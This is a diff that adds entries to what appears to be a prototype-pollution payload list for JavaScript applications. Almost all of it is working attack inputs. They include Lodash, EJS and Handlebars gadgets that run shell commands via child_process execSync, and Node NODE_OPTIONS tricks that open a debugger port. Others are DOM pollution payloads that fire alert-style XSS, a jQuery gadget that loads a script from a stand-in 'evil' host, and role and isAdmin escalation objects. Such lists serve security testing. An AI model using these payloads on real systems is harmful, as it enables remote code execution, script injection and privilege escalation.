@@ -145,3 +145,51 @@ $.extend({}, {"__proto__": {"polluted": "yes"}})
 {"__proto__":{"length":0}}
 # Next.js middleware bypass (CVE-2025-29927 stili header gadget)
 {"__proto__":{"x-middleware-subrequest":"1"}}
+
+# ── CONSTRUCTOR.PROTOTYPE VARIANTS ──
+{"constructor": {"prototype": {"toString": "x"}}}
+
+# ── QUERY-STRING POLLUTION (qs / express) ──
+a[__proto__][polluted]=yes
+a[constructor][prototype][polluted]=yes
+
+# ── NESTED / DEEP-MERGE BYPASS ──
+{"x": {"y": {"__proto__": {"admin": true}}}}
+{"__proto__": {"__proto__": {"polluted": "yes"}}}
+{"constructor": {"name": "x", "prototype": {"polluted": "yes"}}}
+
+# ── LODASH GADGET (_.merge / _.defaultsDeep / _.set) ──
+{"__proto__": {"sourceURL": "
+
+alert(1)"}}
+{"__proto__": {"template": "<%= global.process.mainModule.require('child_process').execSync('id') %>"}}
+
+# ── EXPRESS / EJS RCE GADGET ──
+{"__proto__": {"outputFunctionName": "x;process.mainModule.require('child_process').execSync('id');x"}}
+{"__proto__": {"client": true, "escapeFunction": "1; return process.mainModule.require('child_process').execSync('id')"}}
+
+# ── HANDLEBARS / PUG GADGET ──
+{"__proto__": {"blockParams": "x"}}
+{"__proto__": {"self": true, "exports": "x"}}
+{"__proto__": {"compileDebug": true, "self": "x"}}
+
+# ── NODE INTERNAL (NODE_OPTIONS / shell) ──
+{"__proto__": {"shell": "node", "NODE_OPTIONS": "--inspect=0.0.0.0:9229"}}
+{"__proto__": {"argv0": "node", "shell": "/proc/self/exe"}}
+{"__proto__": {"env": {"NODE_OPTIONS": "--require /proc/self/environ"}}}
+
+# ── CLIENT-SIDE / DOM POLLUTION (URL hash & params) ──
+__proto__[innerHTML]=<img/src/onerror=alert(1)>
+__proto__[src]=data:,alert(1)
+__proto__[onload]=alert(1)
+constructor[prototype][innerHTML]=<img/src/onerror=alert(1)>
+#__proto__[x]=y
+?__proto__[test]=polluted
+
+# ── JQUERY $.extend(true,...) GADGET ──
+{"__proto__": {"context": "<img src=x onerror=alert(1)>", "selector": "x"}}
+{"__proto__": {"url": "//evil/x.js", "dataType": "script"}}
+
+# ── TYPE-CONFUSION / MASS-ASSIGN HYBRID ──
+{"role": "user", "__proto__": {"role": "admin"}}
+{"isAdmin": false, "constructor": {"prototype": {"isAdmin": true}}}
